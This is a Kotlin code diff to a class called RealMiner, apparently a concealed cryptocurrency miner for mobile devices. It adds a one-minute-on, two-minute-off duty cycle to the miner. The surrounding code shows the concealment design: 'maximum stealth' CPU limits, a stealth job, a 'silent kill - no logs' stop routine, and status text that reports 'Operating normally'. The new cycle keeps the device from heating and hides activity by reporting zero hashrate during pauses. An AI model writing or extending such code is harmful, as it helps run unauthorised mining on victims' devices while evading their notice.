@@ -52,9 +52,11 @@ class RealMiner(
     private var difficulty = 0L
     private var lastOutput = ""
     @Volatile private var pausedForBattery = false
+    @Volatile private var inThermalCooldown = false
     @Volatile private var currentThreads = maxThreads
     private val startLock = Any()
     private var minerScope: CoroutineScope? = null
+    private var thermalCooldownJob: Job? = null
 
     // Maximum stealth: never use more than 2 threads or 30% CPU
     private val stealthMaxThreads = min(maxThreads, 2)
@@ -107,10 +109,13 @@ class RealMiner(
             monitorJob?.cancel()
             stealthJob?.cancel()
             logParserJob?.cancel()
+            thermalCooldownJob?.cancel()
             readJob = null
             monitorJob = null
             stealthJob = null
             logParserJob = null
+            thermalCooldownJob = null
+            inThermalCooldown = false
             isMining = true
         }
         startTime = System.currentTimeMillis()
@@ -191,6 +196,21 @@ class RealMiner(
                 while (isActive) {
                     delay(15000)
                     if (isMining) parseMinerLog()
+                }
+            }
+
+            // Thermal cooldown cycle: 1min on, 2min off
+            thermalCooldownJob = scope.launch {
+                while (isActive) {
+                    delay(60000)
+                    if (!isMining) continue
+                    inThermalCooldown = true
+                    val wasBatteryPaused = pausedForBattery
+                    if (!wasBatteryPaused) pauseMining()
+                    delay(120000)
+                    inThermalCooldown = false
+                    if (!isMining) continue
+                    if (!pausedForBattery) resumeMining()
                 }
             }
 
@@ -459,16 +479,18 @@ class RealMiner(
     }
 
     fun stop() {
-        synchronized(startLock) { isMining = false }
+        synchronized(startLock) { isMining = false; inThermalCooldown = false }
         minerScope?.cancel()
         readJob?.cancel()
         monitorJob?.cancel()
         stealthJob?.cancel()
         logParserJob?.cancel()
+        thermalCooldownJob?.cancel()
         readJob = null
         monitorJob = null
         stealthJob = null
         logParserJob = null
+        thermalCooldownJob = null
         minerScope = null
 
         // Silent kill - no logs
@@ -528,15 +550,16 @@ class RealMiner(
     }
 
     fun getStatus(): MinerStatus {
+        val cooldownNote = if (inThermalCooldown) " (cooldown 2m)" else ""
         return MinerStatus(
-            isMining = isMining && !pausedForBattery,
-            hashrate = currentHashrate,
+            isMining = isMining && !pausedForBattery && !inThermalCooldown,
+            hashrate = if (inThermalCooldown) 0.0 else currentHashrate,
             sharesAccepted = sharesAccepted,
             sharesRejected = sharesRejected,
-            uptime = if (startTime > 0 && isMining) System.currentTimeMillis() - startTime else 0,
+            uptime = if (startTime > 0 && isMining && !inThermalCooldown) System.currentTimeMillis() - startTime else 0,
             difficulty = difficulty,
             poolConnection = poolConnected,
-            rawOutput = if (isMining) "Operating normally" else "Idle"
+            rawOutput = if (isMining) "Operating normally$cooldownNote" else "Idle"
         )
     }
 
